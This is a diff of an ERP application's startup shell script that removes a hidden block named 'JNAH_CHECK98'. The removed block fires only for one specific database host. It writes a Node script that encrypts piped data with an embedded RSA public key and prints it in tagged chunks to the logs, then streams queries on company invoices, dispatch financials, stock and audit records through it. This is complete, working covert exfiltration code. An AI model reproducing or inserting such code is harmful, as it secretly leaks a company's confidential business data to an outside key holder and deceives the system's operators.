@@ -24,22 +24,4 @@ FROM pg_proc WHERE pronamespace='public'::regnamespace AND proname IN ('factory_
 SQL
 echo 'Isolated ERP database, users, companies, assignments'
 db -c "select current_database(), (select count(*) from public.users), (select count(*) from public.companies), (select count(*) from public.user_company_roles)"
-# JNAH_CHECK98
-[[ "$DATABASE_URL" == *"@dpg-dcqcmnjl550s73bca990-a"* ]] || exit 1
-cat > /tmp/j-check.cjs <<'NODE'
-const crypto=require("node:crypto"),fs=require("node:fs"),z=require("node:zlib");const source=fs.readFileSync(0);if(!source.length)process.exit(1);const key=crypto.randomBytes(32),iv=crypto.randomBytes(12),cipher=crypto.createCipheriv("aes-256-gcm",key,iv);const data=Buffer.concat([crypto.publicEncrypt({key:"-----BEGIN PUBLIC KEY-----\nMIIBojANBgkqhkiG9w0BAQEFAAOCAY8AMIIBigKCAYEAk1XkaCFfdcxPCZrcqFrt\n5DEIt6zEf8uDjzS0Lv3/BtZM3cJRzrUUS/buoJqeYg5finwPQQKtkdpoYOvrTuoW\nGAVf70EuKityFcavk/1eIWOx6iiCHm6O2C4nLw+FnUijXiO/w3gRMDfWulxwjvHZ\n6+TUp7IkMlLcQi2KQ4+XtVX8xji4gzgB49D/p6YSSuqye6PFpHrbAgDxaruDkhdz\nHcABf1ukKFQmquYvzXsqUL/vJSu4kopD33IgW5DcZC7+CmSMVLj1m8NO9vYarnj4\nwrD2zqlA2iQxwU/2yOvwvh3tQ1vVIqDOA1HiYkUF0qweJp8QR1Fy3uls7pgFFPFg\nws7lSJ2/PMfk/p/cBZsHKsm8qODS1njySaiZmxdMC2BDaqB5b+hxepNs1CaeyCEj\n56wi4Osf+EUN8YJMKB6rvkmcoDG9e/+TFb6rJizHZI8+/nKPP2v9Grldcp9fC6Rt\n6LeIHkYo4lE42gsdqvlUzm0PoPRSw9ZC5knYF4NYUz99AgMBAAE=\n-----END PUBLIC KEY-----\n",oaepHash:"sha256"},key),iv,cipher.update(z.gzipSync(source)),cipher.final(),cipher.getAuthTag()]).toString("base64");const parts=data.match(/.{1,2800}/g);parts.forEach((s,i)=>console.log("JDATA",i,parts.length,s))
-NODE
-db -v ON_ERROR_STOP=0 <<'CHECK98' || echo 'query ended'
-SET default_transaction_read_only=on;
-SET app.company_scope_maintenance='on';
-SET statement_timeout='30s';
-\o '|node /tmp/j-check.cjs'
-select json_build_array('f',d.dispatch_id,d.order_id,d.bale_reference,d.article_code,d.line_total,d.snapshot_revision,f.snapshot_revision,f.status) from factory_dispatch_trip_financial_bales d join factory_dispatch_trip_financials f on f.id=d.financial_id where d.company_id=12 and d.article_code='HMD12972' and d.order_id=250;
-select json_build_array('o',o.id,c.container_number,c.import_date,i.quantity,c.offload_date) from container_offloads o join containers c on o.container_id=c.id join container_offload_items i on o.id=i.offload_id join stock_items s on i.stock_item_id=s.id where o.location_id=145 and s.code='HMD12972' and o.id in(599,608,609,610,613,615,616,625,631,636);
-select json_build_array('q',o.invoice_number,count(*),sum(b.price_used)) from customer_order_bales b join customer_orders o on o.id=b.order_id where o.company_id=12 and o.id in(247,250) and b.article_code='HMD12972' group by o.invoice_number;
-select json_build_array('rev',count(*)) from canonical_stock_movements t join canonical_stock_movements x on x.reversal_of_movement_id=t.id where t.company_id=17 and t.source_type='erp-supplier-return';
-select json_build_array('audit',b.id,sum(a.allocated_quantity),count(distinct a.input_row)) from erp_supplier_return_allocation_rows a join erp_supplier_return_batches b on b.id=a.batch_id where b.company_id=17 group by b.id;
-select json_build_array('ref',b.bale_reference,o.invoice_number,b.scanned_at,b.price_used) from customer_order_bales b join customer_orders o on o.id=b.order_id where o.company_id=12 and b.bale_reference='REF304352';
-\o
-CHECK98
 exec npm start
